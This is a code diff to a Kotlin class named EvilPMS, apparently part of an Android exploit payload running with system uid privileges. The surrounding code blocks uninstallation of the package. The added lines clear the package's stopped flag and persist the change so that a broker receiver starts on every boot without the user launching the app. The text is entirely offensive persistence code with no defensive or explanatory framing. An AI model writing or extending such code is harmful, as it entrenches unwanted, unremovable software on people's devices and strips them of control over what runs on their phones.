@@ -130,6 +130,13 @@ class EvilPMS {
                         if (uid == Process.SYSTEM_UID) {
                             Log.e(TAG, "[+] uid=1000 confirmed, blocking uninstall")
                             pm.setBlockUninstallLPw(0, packageName, true)
+                            // Clear the stopped flag a fresh install carries, so BrokerBootReceiver gets BOOT_COMPLETED
+                            // on every boot with no manual app launch. Best-effort; persisted by writeSettings.
+                            runCatching {
+                                pm.setStopped(packageName, false, 0)
+                                pm.writeSettings()
+                                Log.e(TAG, "[+] cleared stopped flag; broker will republish at boot")
+                            }.onFailure { Log.e(TAG, "[!] couldn't clear stopped flag: $it") }
                             context.startActivity(
                                 Intent().setClassName(packageName, "$packageName.MainActivity")
                                     .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
